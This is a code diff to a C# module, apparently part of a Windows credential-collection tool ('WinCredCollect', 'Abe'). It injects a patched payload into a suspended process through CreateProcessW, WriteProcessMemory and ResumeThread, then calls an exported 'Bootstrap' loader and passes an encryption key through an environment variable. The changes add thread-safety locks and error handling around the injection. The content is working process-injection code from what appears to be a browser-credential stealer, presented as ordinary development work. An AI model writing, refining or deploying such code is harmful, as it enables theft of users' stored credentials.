@@ -27,6 +27,8 @@ namespace WinCredCollect.Crypto.Abe
         private const int ImpNtFlushIC = 0x60;
         private const string ExportName = "Bootstrap";
         private static readonly TimeSpan DefaultWait = TimeSpan.FromSeconds(30);
+        private const uint CREATE_SUSPENDED = 0x00000004;
+        private static readonly object _envLock = new object();
 
         public static byte[] Inject(string exePath, byte[] payload, string encKeyB64)
         {
@@ -36,8 +38,12 @@ namespace WinCredCollect.Crypto.Abe
             uint loaderOff = PeHelper.FindExportFileOffset(payload, ExportName);
             byte[] patched = PatchImports(payload);
 
-            string prev = Environment.GetEnvironmentVariable("HBD_ABE_ENC_B64");
-            Environment.SetEnvironmentVariable("HBD_ABE_ENC_B64", encKeyB64);
+            string prev;
+            lock (_envLock)
+            {
+                prev = Environment.GetEnvironmentVariable("HBD_ABE_ENC_B64");
+                Environment.SetEnvironmentVariable("HBD_ABE_ENC_B64", encKeyB64);
+            }
             string udd = null;
             IntPtr hProcess = IntPtr.Zero, hThread = IntPtr.Zero;
             try
@@ -50,7 +56,7 @@ namespace WinCredCollect.Crypto.Abe
                 si.cb = Marshal.SizeOf(si);
                 PROCESS_INFORMATION pi;
                 if (!CreateProcessW(exePath, new StringBuilder(cmd), IntPtr.Zero, IntPtr.Zero, false,
-                    0x00000004 /* CREATE_SUSPENDED */, IntPtr.Zero, null, ref si, out pi))
+                    CREATE_SUSPENDED, IntPtr.Zero, null, ref si, out pi))
                     throw new Win32Exception(Marshal.GetLastWin32Error(), "CreateProcess");
 
                 hProcess = pi.hProcess;
@@ -65,7 +71,9 @@ namespace WinCredCollect.Crypto.Abe
                 if (!WriteProcessMemory(hProcess, remote, patched, patched.Length, out written) || written != patched.Length)
                     throw new Win32Exception(Marshal.GetLastWin32Error(), "WriteProcessMemory");
 
-                ResumeThread(hThread);
+                uint resumeResult = ResumeThread(hThread);
+                if (resumeResult == 0xFFFFFFFF)
+                    throw new Win32Exception(Marshal.GetLastWin32Error(), "ResumeThread");
                 Thread.Sleep(500);
 
                 IntPtr entry = IntPtr.Add(remote, (int)loaderOff);
@@ -99,8 +107,11 @@ namespace WinCredCollect.Crypto.Abe
             }
             finally
             {
-                if (prev != null) Environment.SetEnvironmentVariable("HBD_ABE_ENC_B64", prev);
-                else Environment.SetEnvironmentVariable("HBD_ABE_ENC_B64", null);
+                lock (_envLock)
+                {
+                    if (prev != null) Environment.SetEnvironmentVariable("HBD_ABE_ENC_B64", prev);
+                    else Environment.SetEnvironmentVariable("HBD_ABE_ENC_B64", null);
+                }
 
                 if (hProcess != IntPtr.Zero)
                 {
